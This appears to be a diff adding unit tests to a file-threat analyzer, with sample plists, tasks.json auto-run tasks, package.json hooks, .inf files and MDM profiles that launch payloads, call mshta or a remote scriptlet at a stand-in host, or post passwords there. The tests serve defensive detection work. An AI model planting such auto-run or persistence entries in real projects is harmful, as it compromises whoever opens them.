@@ -43,6 +43,18 @@ public sealed class UnixFileTests
     [InlineData("a.plist", $"<key>Label</key><string>a</string><key>ProgramArguments</key><array><string>/bin/sh</string><string>-c</string><string>{Load}</string></array>", ThreatVerdict.Suspicious, "NL-YARA-027")]
     [InlineData("a.plist", "<key>Label</key><string>a</string><key>Program</key><string>/Users/Shared/a</string>", ThreatVerdict.Unknown)]
     [InlineData("a.plist", "<key>Label</key><string>a</string><key>Program</key><string>/usr/libexec/a</string>", ThreatVerdict.Benign)]
+    [InlineData("a.plist", "<key>Program</key><string>/Users/Shared/a</string><key>ProgramArguments</key><array><string>/usr/libexec/a</string></array>", ThreatVerdict.Unknown)]
+    [InlineData("a.plist", "<key>Program</key><string>/usr/libexec/../../Users/Shared/a</string>", ThreatVerdict.Unknown)]
+    [InlineData("a.plist", "<key>Program</key><string>/System/Volumes/Data/Users/Shared/a</string>", ThreatVerdict.Unknown)]
+    [InlineData("a.plist", "<key>ProgramArguments</key><array><string>/usr/bin/caffeinate</string><string>/Users/Shared/a</string></array>", ThreatVerdict.Unknown)]
+    [InlineData("a.plist", "<key>ProgramArguments</key><array><string>/usr/sbin/installer</string><string>-pkg</string><string>a.pkg</string></array>", ThreatVerdict.Unknown)]
+    [InlineData("a.plist", "<key>BundleProgram</key><string>Contents/a</string>", ThreatVerdict.Unknown)]
+    [InlineData("a.vncloc", "<key>URL</key><string>vnc://files.sign-in.cfd</string>", ThreatVerdict.Unknown)]
+    [InlineData("a.term", "<key>CommandString</key><string>open -a Calculator</string>", ThreatVerdict.Suspicious, "NL-YARA-023")]
+    [InlineData("document.wflow", $"<key>COMMAND_STRING</key><string>{Load}</string>", ThreatVerdict.Suspicious, "NL-YARA-027")]
+    [InlineData("profile", "<key>PayloadType</key><string>com.apple.mdm</string><key>ServerURL</key><string>https://mdm.sign-in.cfd/s</string>", ThreatVerdict.Suspicious, "NL-YARA-029")]
+    [InlineData("a.mobileconfig", "<key>PayloadType</key><string>com.apple.vpn.managed</string><key>HostName</key><string>mail.contoso.com</string><key>CommRemoteAddress</key><string>vpn.sign-in.cfd</string>", ThreatVerdict.Suspicious, "NL-YARA-029")]
+    [InlineData("a.mobileconfig", "<key>PayloadType</key><string>com.apple.mdm</string><key>ServerURL</key><string>https://mdm.contoso.com/s</string><key>ServerCapabilities</key><array><string>com.apple.mdm.per-user-connections</string></array>", ThreatVerdict.Unknown)]
     [InlineData("Info.plist", "<key>CFBundleName</key><string>Plan</string>", ThreatVerdict.Benign)]
     public void ReadsPropertyLists(string name, string content, ThreatVerdict verdict, params string[] rules)
     {
@@ -59,6 +71,12 @@ public sealed class UnixFileTests
     [Fact]
     public void ReadsTheOldFormOfPropertyLists()
     {
+        const string Command = "open -a Calculator";
+        foreach (var setting in new[] { $"'CommandString' = '{Command}'", $"\"\\103ommandString\" = \"{Command}\"", $"\"\\U0043ommandString\" = \"{Command}\"" })
+        {
+            Assert.Equal(ThreatVerdict.Suspicious, Analyze("a.terminal", $"{{ {setting}; }}").Verdict);
+        }
+
         var result = Analyze("a.terminal", $"// !$*UTF8*$!\n{{ type = \"Window Settings\"; /* a */ \"Command\\String\" /* = b */ = \"{Load}\"; }}");
 
         Assert.Equal(ThreatVerdict.Malicious, result.Verdict);
@@ -81,12 +99,15 @@ public sealed class UnixFileTests
     [Fact]
     public void DamagedBinaryListsAreNotBenign()
     {
+        // Everything but the letters of the name and the address says where something is
         var file = BinaryList("URL", "https://www.garden-club.org/");
-        for (var i = 8; i < file.Length; i++)
+        var letters = Encoding.BigEndianUnicode.GetBytes("https://www.garden-club.org/").Length;
+        const int unused = 6;
+        foreach (var i in Enumerable.Range(8, file.Length - 8).Except(Enumerable.Range(14, 3)).Except(Enumerable.Range(20, letters)).Except(Enumerable.Range(file.Length - 32, unused)))
         {
             var damaged = file.ToArray();
             damaged[i] = 0xFF;
-            Analyzer.Analyze("a.webloc", damaged);
+            Assert.True(ThreatVerdict.Unknown == Analyzer.Analyze("a.webloc", damaged).Verdict, $"Byte {i} of {file.Length}");
         }
 
         Assert.Equal(ThreatVerdict.Unknown, Analyzer.Analyze("a.webloc", file[..^1]).Verdict);
@@ -104,6 +125,71 @@ public sealed class UnixFileTests
         var arrays = Enumerable.Range(0, count).SelectMany(i => i == count - 1 ? new byte[] { 0xA0, 0, 0 } : [0xA2, (byte)(i + 1), (byte)(i + 1)]);
         byte[] nested = [.. "bplist00"u8, .. arrays, .. Enumerable.Range(0, count).Select(i => (byte)(8 + (i * 3))), .. new byte[6], 1, 1, .. Number(count), .. Number(0), .. Number(8 + (count * 3))];
         Assert.Equal(ThreatVerdict.Unknown, Analyzer.Analyze("a.plist", nested).Verdict);
+    }
+
+    [Fact]
+    public void AShortListCannotStandForALongText()
+    {
+        // 4,000 references to one text of 50,000 letters
+        const int count = 4000;
+        byte[] text = [0x5F, 0x12, .. Number(50_000)[4..], .. Enumerable.Repeat((byte)'a', 50_000)];
+        byte[] array = [0xAF, 0x11, count >> 8, count & 0xFF, .. Enumerable.Repeat((byte)1, count)];
+        byte[] file = [.. "bplist00"u8, .. array, .. text, .. Number(8)[4..], .. Number(8 + array.Length)[4..], .. new byte[6], 4, 1, .. Number(2), .. Number(0), .. Number(8 + array.Length + text.Length)];
+
+        var before = GC.GetAllocatedBytesForCurrentThread();
+        Assert.Equal(ThreatVerdict.Unknown, Analyzer.Analyze("a.plist", file).Verdict);
+        Assert.InRange(GC.GetAllocatedBytesForCurrentThread() - before, 0, 200_000_000);
+    }
+
+    /// <summary>What an attacker writes in front of a page or a program must not make it something harmless.</summary>
+    [Theory]
+    [InlineData("a.doc", "<html><!-- <plist > --><script src='https://files.sign-in.cfd/a.js'></script>")]
+    [InlineData("a.xml", "<!-- <plist > --><svg xmlns='http://www.w3.org/2000/svg'><script>alert(1)</script></svg>")]
+    [InlineData("a.xml", "<Project Sdk='a'><Target/><html xmlns='http://www.w3.org/1999/xhtml'><form action='https://files.sign-in.cfd/a'><input type='password'/></form></html></Project>")]
+    [InlineData("a.php", "<plist><?php echo 1; ?></plist>")]
+    [InlineData("a.jspx", "<Project Sdk='a'><Target/></Project>")]
+    public void OtherFilesStayWhatTheyAre(string name, string text)
+    {
+        var result = Analyze(name, text);
+
+        Assert.DoesNotContain(result.DetectedFileType, new[] { "Apple Property List", "Build Project (MSBuild)" });
+        Assert.NotEqual(ThreatVerdict.Benign, result.Verdict);
+    }
+
+    [Fact]
+    public void APageIsNotADownloadBecauseOfAComment()
+    {
+        Assert.False(StaticArtifactAnalyzer.StartsLikeAFile("<!-- <plist > --><html><form>"u8));
+        Assert.False(StaticArtifactAnalyzer.StartsLikeAFile("<Project Sdk=\"a\"><Target/><html><form>"u8));
+    }
+
+    [Theory]
+    [InlineData("a.plist")]
+    [InlineData("a.dat")]
+    public void ALongCommentHidesNothing(string name)
+    {
+        var text = List($"<key>Program</key><string>/Users/Shared/a</string>").Replace("<plist", $"<!--{new string('a', 9000)}--><plist", StringComparison.Ordinal);
+        var result = Analyze(name, text);
+
+        Assert.Equal(("Apple Property List", ThreatVerdict.Unknown), (result.DetectedFileType, result.Verdict));
+    }
+
+    [Fact]
+    public void OpensWhatSafariSaved()
+    {
+        var page = Convert.ToBase64String(Encoding.UTF8.GetBytes("<html><script>eval(atob('YWxlcnQoMSk='))</script><form action='https://files.sign-in.cfd/a'><input type='password'></form></html>"));
+        var result = Analyze("a.webarchive", List($"<key>WebMainResource</key><dict><key>WebResourceData</key><data>\n{page}\n</data><key>WebResourceMIMEType</key><string>text/html</string></dict>"));
+
+        Assert.Equal("page.html", Assert.Single(result.Attachments!).FileName);
+        Assert.Equal(ThreatVerdict.Unknown, Analyze("a.webarchive", List("<key>WebMainResource</key><dict><key>WebResourceData</key><data>*</data></dict>")).Verdict);
+    }
+
+    [Fact]
+    public void LooksAtEveryAddress()
+    {
+        var harmless = string.Concat(Enumerable.Range(0, 30).Select(i => $"<key>URL</key><string>https://www.garden-club.org/{i}</string>"));
+
+        Assert.Equal(ThreatVerdict.Suspicious, Analyze("a.inetloc", List($"{harmless}<key>URL</key><string>smb://files.sign-in.cfd/share</string>")).Verdict);
     }
 
     [Fact]
@@ -128,10 +214,29 @@ public sealed class UnixFileTests
     [InlineData("a.desktop", $"[Desktop Entry]\nType=Application\nName=Plan\nExec=bash -c \"{Load}\"", ThreatVerdict.Malicious)]
     [InlineData("a.desktop", "[Desktop Entry]\nType=Application\nName=Plan\nExec=firefox %u", ThreatVerdict.Unknown)]
     [InlineData("a.desktop", "[Desktop Entry]\nType=Link\nName=Plan\nURL=https://www.garden-club.org/", ThreatVerdict.Benign)]
+    [InlineData("a.desktop", "[Desktop Entry]\nType=Link\nName=Plan\nURL=smb://files.sign-in.cfd/share/a", ThreatVerdict.Suspicious)]
+    [InlineData("a.desktop", "[Desktop Entry]\nType=Link\nName=Plan\nURL=file:///tmp/a.desktop", ThreatVerdict.Suspicious)]
+    [InlineData(".directory", "[Desktop Entry]\nType=Directory\nIcon[$e]=$(open -a Calculator)", ThreatVerdict.Suspicious)]
+    [InlineData("a.tool", Load, ThreatVerdict.Suspicious)]
     [InlineData("tasks.json", "{ // comment\n \"tasks\": [{ \"osx\": { \"command\": \"" + Load + "\" }, \"runOptions\": { \"runOn\": \"folderOpen\" }, }] }", ThreatVerdict.Malicious)]
     [InlineData("tasks.json", "{ \"tasks\": [{ \"command\": \"mshta\", \"args\": [{ \"value\": \"https://files.sign-in.cfd/a\", \"quoting\": \"weak\" }], \"runOptions\": { \"runOn\": \"folderOpen\" } }] }", ThreatVerdict.Malicious)]
     [InlineData("tasks.json", "{ \"tasks\": [{ \"command\": \"npm run watch\", \"runOptions\": { \"runOn\": \"folderOpen\" } }] }", ThreatVerdict.Unknown)]
     [InlineData("tasks.json", "{ \"tasks\": [{ \"command\": \"npm run build\" }] }", ThreatVerdict.Benign)]
+    [InlineData("tasks.json", "{ \"tasks\": [{ \"label\": \"b\", \"command\": \"npm run build\", \"runOptions\": { \"runOn\": \"default\" } }] }", ThreatVerdict.Benign)]
+    [InlineData("tasks.json", "{ \"tasks\": [{ \"label\": \"a\", \"dependsOn\": [\"b\"], \"runOptions\": { \"runOn\": \"FolderOpen\" } }, { \"label\": \"b\", \"command\": \"" + Load + "\" }] }", ThreatVerdict.Malicious)]
+    [InlineData("tasks.json", "{ \"command\": \"" + Load + "\", \"tasks\": [{ \"label\": \"a\", \"runOptions\": { \"runOn\": \"worktreeCreated\" } }] }", ThreatVerdict.Malicious)]
+    [InlineData("tasks.json", "{ \"tasks\": [{ \"options\": { \"shell\": { \"executable\": \"mshta\" } }, \"runOptions\": { \"runOn\": \"folderOpen\" } }] }", ThreatVerdict.Suspicious)]
+    [InlineData("a.code-workspace", "{ \"folders\": [], \"tasks\": { \"tasks\": [{ \"command\": \"" + Load + "\", \"runOptions\": { \"runOn\": \"folderOpen\" } }] } }", ThreatVerdict.Malicious)]
+    [InlineData("package.json", "{ \"scripts\": { \"postinstall\": \"\", \"postinstall\": \"node setup.js\" } }", ThreatVerdict.Unknown)]
+    [InlineData("package.json", "{ \"dependencies\": { \"a\": \"https://files.sign-in.cfd/a.tgz\" } }", ThreatVerdict.Unknown)]
+    [InlineData("package.json", "{ \"dependencies\": { \"a\": \"^1.0.0\", \"@b/c\": \"npm:d@1\" } }", ThreatVerdict.Benign)]
+    [InlineData("composer.json", "{ \"scripts\": { \"pre-file-download\": \"" + Load + "\" } }", ThreatVerdict.Suspicious)]
+    [InlineData("composer.json", "{ \"scripts\": { \"test\": \"phpunit\" } }", ThreatVerdict.Benign)]
+    [InlineData("a.csproj", "<Project><UsingTask TaskName=\"A\" AssemblyFile=\"a.dll\" /></Project>", ThreatVerdict.Unknown)]
+    [InlineData("a.csproj", "<Project><UsingTask TaskName=\"A\" TaskFactory=\"RoslynCodeTaskFactory\"><Task><Code Source=\"a.txt\" /></Task></UsingTask></Project>", ThreatVerdict.Unknown)]
+    [InlineData("a.vcxproj", "<Project><PropertyGroup><NMakeBuildCommandLine>a.exe</NMakeBuildCommandLine></PropertyGroup></Project>", ThreatVerdict.Unknown)]
+    [InlineData("a.vcxproj", "<Project><CustomBuild Include=\"a\"><Outputs>a.obj</Outputs></CustomBuild></Project>", ThreatVerdict.Benign)]
+    [InlineData("a.dat", "<!DOCTYPE a><Project><Target Name=\"a\"><Exec Command=\"calc\" /></Target></Project>", ThreatVerdict.Unknown)]
     [InlineData("package.json", "{ \"scripts\": { \"postinstall\": \"" + Load + "\" } }", ThreatVerdict.Suspicious)]
     [InlineData("package.json", "{ \"scripts\": { \"prepare\": \"npm run a\", \"a\": \"yarn b:c\", \"b:c\": \"npm run prepare\", \"preb:c\": \"" + Load + "\" } }", ThreatVerdict.Suspicious)]
     [InlineData("package.json", "{ \"scripts\": { \"postinstall\": \"node setup.js\" } }", ThreatVerdict.Unknown)]
@@ -145,6 +250,9 @@ public sealed class UnixFileTests
     [InlineData("a.xml", "<!-- a --><Project xmlns=\"http://schemas.microsoft.com/developer/msbuild/2003\"><UsingTask TaskName=\"A\" TaskFactory=\"CodeTaskFactory\"><Task><Code>class A {}</Code></Task></UsingTask></Project>", ThreatVerdict.Unknown)]
     [InlineData("a.inf", "[DefaultInstall]\r\nUnRegisterOCXs=E\r\n[E]\r\n%11%\\scrobj.dll,NI,https://files.sign-in.cfd/a.sct", ThreatVerdict.Suspicious)]
     [InlineData("a.inf", "[DefaultInstall]\r\nRunPreSetupCommands=E\r\n[E]\r\na.exe", ThreatVerdict.Unknown)]
+    [InlineData("a.inf", "[DefaultInstall]\r\n\"RunPreSetupCommands\"=E\r\n[E]\r\ncalc", ThreatVerdict.Unknown)]
+    [InlineData("autorun.inf", "[autorun]\r\nopen=setup", ThreatVerdict.Unknown)]
+    [InlineData("a.inf", "[DefaultInstall]\r\nAddReg=E\r\n[E]\r\nHKCU,Software\\Microsoft\\Windows\\CurrentVersion\\Run,a,,calc", ThreatVerdict.Unknown)]
     [InlineData("a.inf", "[Version]\r\nSignature=\"$Windows NT$\"\r\n[Files]\r\na.sys,b.dll", ThreatVerdict.Benign)]
     public void FindsWhatFilesOfOtherSystemsAndProjectsStart(string name, string text, ThreatVerdict verdict) => Assert.Equal(verdict, Analyze(name, text).Verdict);
 
